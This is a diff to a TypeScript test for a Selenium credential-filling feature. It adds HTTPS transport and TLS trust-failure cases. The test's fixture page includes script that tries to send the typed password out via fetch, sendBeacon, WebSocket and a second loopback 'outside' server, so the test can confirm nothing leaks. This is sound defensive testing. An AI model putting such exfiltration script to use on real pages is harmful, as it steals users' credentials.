@@ -1,4 +1,4 @@
-import { createServer } from 'node:http'
+import { seleniumCredentialTestTransport } from './selenium-https-credential-test-fixture'
 import { createServer as createSocketServer } from 'node:net'
 import { chmod, mkdir, mkdtemp, readFile, readdir, rm, writeFile } from 'node:fs/promises'
 import { tmpdir } from 'node:os'
@@ -114,9 +114,19 @@ async function filesBelow(dir: string): Promise<string[]> {
   return files
 }
 
-it.skipIf(!process.env.CHROME_BIN || !process.env.CHROMEDRIVER_PATH || process.platform === 'win32')(
-  'fills synthetic brokered and portable native Selenium credentials under shield; zero network egress, no secret logs/files, honest fail and cancellation',
-  async () => {
+const credentialTransports = [
+  { ownedHttps: false, protocol: 'HTTP' },
+  ...(process.env.APPRAISE_SE_OWNED_HTTPS_PROOF === '1' ? [{ ownedHttps: true, protocol: 'HTTPS' }] : []),
+]
+it
+  .skipIf(
+    process.env.APPRAISE_SE_OWNED_HTTPS_PROOF !== '1' &&
+      (!process.env.CHROME_BIN || !process.env.CHROMEDRIVER_PATH || process.platform === 'win32'),
+  )
+  .each(credentialTransports)(
+  'fills synthetic $protocol native Selenium credentials under shield; zero egress, no secret logs/files, honest fail and cancellation',
+  async ({ ownedHttps }) => {
+    const transport = await seleniumCredentialTestTransport(ownedHttps)
     const root = await mkdtemp(path.join(tmpdir(), 'selenium-credential-'))
     const username = 'synthetic_user_' + randomBytes(8).toString('hex'),
       password = 'Synthetic!' + randomBytes(12).toString('hex'),
@@ -124,6 +134,10 @@ it.skipIf(!process.env.CHROME_BIN || !process.env.CHROMEDRIVER_PATH || process.p
       token = randomBytes(32).toString('hex')
     const modeId = 'fixture-environment'
     const secrets = [username, password, wrong, token]
+    if (ownedHttps) {
+      const directory = transport.environment.APPRAISE_NATIVE_HTTPS_DIRECTORY
+      secrets.push(directory, await readFile(path.join(directory, 'private-key.pem'), 'utf8'))
+    }
     const noSecret = (value: string | Buffer, label: string) => {
       for (const secret of secrets) expect(Buffer.from(value).includes(Buffer.from(secret)), label).toBe(false)
     }
@@ -144,31 +158,33 @@ it.skipIf(!process.env.CHROME_BIN || !process.env.CHROMEDRIVER_PATH || process.p
     await writeFile(
       wrapper,
       `#!/bin/sh
-clean=1
-for var in APPRAISE_ENV_USERNAME APPRAISE_ENV_PASSWORD APPRAISE_NATIVE_CREDENTIAL_TOKEN APPRAISE_NATIVE_CREDENTIAL_SOCKET FIXTURE_SECRET_ALIAS; do
- if printenv "$var" >/dev/null 2>&1; then clean=0; fi
-done
-for arg in "$@"; do
- h=$(printf '%s' "$arg"|sha256sum|cut -d' ' -f1)
- case "$h" in ${hashes.join('|')}) clean=0;; esac
-done
-printf '%s\\n' "$clean" >> ${quoted(auditPath)}
-exec ${quoted(driver)} "$@"
-`,
+  clean=1
+  for var in APPRAISE_ENV_USERNAME APPRAISE_ENV_PASSWORD APPRAISE_NATIVE_CREDENTIAL_TOKEN APPRAISE_NATIVE_CREDENTIAL_SOCKET APPRAISE_NATIVE_HTTPS_POLICY APPRAISE_NATIVE_HTTPS_DIRECTORY APPRAISE_NATIVE_HTTPS_TRUST_HASH FIXTURE_SECRET_ALIAS; do
+   if printenv "$var" >/dev/null 2>&1; then clean=0; fi
+  done
+  for arg in "$@"; do
+   h=$(printf '%s' "$arg"|sha256sum|cut -d' ' -f1)
+   case "$h" in ${hashes.join('|')}) clean=0;; esac
+  done
+  printf '%s\\n' "$clean" >> ${quoted(auditPath)}
+  exec ${quoted(driver)} "$@"
+  `,
       { mode: 0o700 },
     )
     await chmod(wrapper, 0o700)
     let pageHits = 0,
+      wrongTransportHits = 0,
       leakHits = 0,
       outsideHits = 0
-    const outside = createServer((_req, res) => {
+    const outside = transport.createServer((_req, res) => {
       outsideHits++
       res.end('outside')
     })
     await new Promise<void>(resolve => outside.listen(0, '127.0.0.1', resolve))
     const outer = outside.address()
     if (!outer || typeof outer === 'string') throw Error('No external fixture')
-    const server = createServer((req, res) => {
+    const server = transport.createServer((req, res) => {
+      if (ownedHttps !== ('encrypted' in req.socket && req.socket.encrypted === true)) wrongTransportHits++
       if (req.url?.startsWith('/leak')) {
         leakHits++
         res.end('must not hit')
@@ -182,11 +198,11 @@ exec ${quoted(driver)} "$@"
       const egress = req.url === '/egress'
       res.setHeader('Content-Type', 'text/html')
       res.end(`<!doctype html><input id="username" type="text" autocomplete="username" oninput="update(event)">
-   <input id="password" type="password" oninput="update(event)"><input id="comment" type="text"><p id="status">waiting</p><p id="echo"></p>
-   <script>async function update(event){const u=document.getElementById('username').value,p=document.getElementById('password').value;document.getElementById('echo').textContent=p;
-   ${egress ? `if(event.target.id==='password'&&p.length===${password.length}&&!window.sent){window.sent=true;fetch('/leak?q='+encodeURIComponent(p)).catch(()=>{});fetch('/leak',{method:'POST',headers:{'Content-Type':'text/plain'},body:p}).catch(()=>{});navigator.sendBeacon('/leak',p);fetch('http://127.0.0.1:${outer.port}/leak?q='+encodeURIComponent(p)).catch(()=>{});try{const socket=new WebSocket('ws://'+location.host+'/leak');socket.onopen=()=>socket.send(p)}catch{}}` : ''}
-   const hash=Array.from(new Uint8Array(await crypto.subtle.digest('SHA-256',new TextEncoder().encode(u+'\\0'+p))),x=>x.toString(16).padStart(2,'0')).join('');
-   document.getElementById('status').textContent=hash===${JSON.stringify(digest)}?'accepted':'rejected'}</script>`)
+     <input id="password" type="password" oninput="update(event)"><input id="comment" type="text"><p id="status">waiting</p><p id="echo"></p>
+     <script>async function update(event){const u=document.getElementById('username').value,p=document.getElementById('password').value;document.getElementById('echo').textContent=p;
+     ${egress ? `if(event.target.id==='password'&&p.length===${password.length}&&!window.sent){window.sent=true;fetch('/leak?q='+encodeURIComponent(p)).catch(()=>{});fetch('/leak',{method:'POST',headers:{'Content-Type':'text/plain'},body:p}).catch(()=>{});navigator.sendBeacon('/leak',p);fetch('${transport.protocol}//127.0.0.1:${outer.port}/leak?q='+encodeURIComponent(p)).catch(()=>{});try{const socket=new WebSocket('${ownedHttps ? 'wss:' : 'ws:'}//'+location.host+'/leak');socket.onopen=()=>socket.send(p)}catch{}}` : ''}
+     const hash=Array.from(new Uint8Array(await crypto.subtle.digest('SHA-256',new TextEncoder().encode(u+'\\0'+p))),x=>x.toString(16).padStart(2,'0')).join('');
+     document.getElementById('status').textContent=hash===${JSON.stringify(digest)}?'accepted':'rejected'}</script>`)
     })
     server.on('upgrade', (_request, socket) => {
       leakHits++
@@ -258,7 +274,7 @@ exec ${quoted(driver)} "$@"
       ])
       const address = server.address()
       if (!address || typeof address === 'string') throw Error('No target fixture')
-      origin = 'http://127.0.0.1:' + address.port
+      origin = transport.protocol + '//127.0.0.1:' + address.port
       const shared = prepareSeleniumArtifact({
         cases: [
           scenario('case', [
@@ -333,7 +349,8 @@ exec ${quoted(driver)} "$@"
           APPRAISE_NATIVE_POLICY: '1',
           APPRAISE_NATIVE_ALLOW_MUTATIONS: '',
           APPRAISE_NATIVE_PERMISSION_MODE: '',
-          APPRAISE_NATIVE_CREDENTIAL_MODE: managed ? 'brokered-http-loopback-v1' : 'isolated-dom-v1',
+          APPRAISE_NATIVE_CREDENTIAL_MODE: managed ? transport.credentialMode : 'isolated-dom-v1',
+          ...transport.environment,
           APPRAISE_NATIVE_CREDENTIAL_SOCKET: managed ? brokerPath : '',
           APPRAISE_NATIVE_CREDENTIAL_TOKEN: managed ? token : '',
           APPRAISE_NATIVE_CREDENTIAL_ENVIRONMENT_ID: managed ? modeId : '',
@@ -378,6 +395,7 @@ exec ${quoted(driver)} "$@"
           reportText: result.stdout,
           exitCode: result.code,
           expectedCases: [{ caseId: caseData.caseId, stepIds: caseData.steps.map(step => step.stepId) }],
+          ...(transport.trustHash ? { expectedHttpsTrustHash: transport.trustHash } : {}),
         }
         const caseResult = parseSeleniumNativeResult(input).cases[0],
           policy = parseSeleniumNativePolicyEvidence(input)[0].policy
@@ -398,20 +416,38 @@ exec ${quoted(driver)} "$@"
       expect(good.brokerRequests).toHaveLength(1)
       expect(good.receipts).toHaveLength(2)
       expect(good.policy).toMatchObject({
-        scope: 'http-loopback-credential-dom-v1',
-        credentialMode: 'brokered-http-loopback-v1',
+        scope: transport.domScope,
+        credentialMode: transport.credentialMode,
+        ...(transport.trustHash ? { tlsTrustHash: transport.trustHash } : {}),
         credentialFillCount: 2,
         credentialRequestId: good.brokerRequests[0].requestId,
       })
       const portable = await run('exported', shared, undefined, { managed: false })
-      expect(portable.result.code).toBe(0)
-      expect(portable.caseResult?.status).toBe('passed')
-      expect(portable.brokerRequests).toHaveLength(0)
-      expect(portable.policy).toMatchObject({
-        scope: 'http-loopback-credential-dom-v1',
-        credentialMode: 'isolated-dom-v1',
-        credentialFillCount: 2,
-      })
+      if (ownedHttps) {
+        expect(portable.result.code).toBe(1)
+        expect(portable.caseResult?.status).toBe('error')
+        expect(portable.policy).toBeNull()
+        expect(portable.pages).toBe(0)
+        expect(portable.brokerRequests).toHaveLength(0)
+        expect(portable.receipts).toHaveLength(0)
+        // Same exact source copied into a second directory, managed via private broker.
+        const retainedExport = await run('exported-managed-copy', shared)
+        expect(retainedExport.caseResult?.status, retainedExport.result.stdout).toBe('passed')
+        expect(retainedExport.policy).toMatchObject({
+          scope: transport.domScope,
+          credentialMode: transport.credentialMode,
+          tlsTrustHash: transport.trustHash,
+        })
+      } else {
+        expect(portable.result.code).toBe(0)
+        expect(portable.caseResult?.status).toBe('passed')
+        expect(portable.brokerRequests).toHaveLength(0)
+        expect(portable.policy).toMatchObject({
+          scope: 'http-loopback-credential-dom-v1',
+          credentialMode: 'isolated-dom-v1',
+          credentialFillCount: 2,
+        })
+      }
       const wrongCase = scenario('wrong', [open(), user, passwordStep, verify])
       const wrongArtifact = prepareSeleniumArtifact({ cases: [wrongCase], changesData: true })
       const failed = await run('wrong', wrongArtifact, wrongCase, { behavior: 'wrong' })
@@ -484,6 +520,34 @@ exec ${quoted(driver)} "$@"
       ])
       expect(cancelledAfter.receipts).toHaveLength(2)
       expect(cancelledAfter.policy).toBeNull()
+      if (ownedHttps) {
+        const invalid = await run('invalid-trust', shared, undefined, {
+          environment: { APPRAISE_NATIVE_HTTPS_TRUST_HASH: 'sha256:' + '0'.repeat(64) },
+        })
+        expect(invalid.caseResult?.status).toBe('error')
+        expect(invalid.pages).toBe(0)
+        expect(invalid.brokerRequests).toHaveLength(0)
+        expect(invalid.receipts).toHaveLength(0)
+        for (const [name, directory] of [
+          ['untrusted-ca', process.env.APPRAISE_SE_UNTRUSTED_TLS_TEST_DIRECTORY],
+          ['upstream-leaf-mismatch', process.env.APPRAISE_SE_MISMATCH_TLS_TEST_DIRECTORY],
+        ] as const) {
+          if (!directory) throw Error('Owned TLS negative fixture required.')
+          const alternate = await seleniumCredentialTestTransport(true, directory)
+          const denied = await run(name, shared, undefined, { environment: alternate.environment })
+          expect(denied.caseResult?.status).toBe('error')
+          expect(denied.pages).toBe(0)
+          expect(denied.brokerRequests).toHaveLength(0)
+          expect(denied.receipts).toHaveLength(2)
+        }
+        const wrongProtocol = await run('wrong-mode', shared, undefined, {
+          environment: { APPRAISE_NATIVE_CREDENTIAL_MODE: 'brokered-http-loopback-v1' },
+        })
+        expect(wrongProtocol.caseResult?.status).toBe('error')
+        expect(wrongProtocol.pages).toBe(0)
+        expect(wrongProtocol.brokerRequests).toHaveLength(0)
+        expect(wrongProtocol.receipts).toHaveLength(0)
+      }
       for (const [name, configuration] of [
         ['managed-env-injection', { environment: { APPRAISE_ENV_PASSWORD: password } }],
         ['no-policy', { environment: { APPRAISE_NATIVE_POLICY: '' } }],
@@ -499,6 +563,7 @@ exec ${quoted(driver)} "$@"
       const audited = (await readFile(auditPath, 'utf8')).trim().split('\n')
       expect(audited.length).toBeGreaterThanOrEqual(9)
       expect(audited.every(row => row === '1')).toBe(true)
+      expect(wrongTransportHits).toBe(0)
       expect(leakHits).toBe(0)
       expect(outsideHits).toBe(0)
       expect(new Set(requests.map(r => r.requestId)).size).toBe(requests.length)
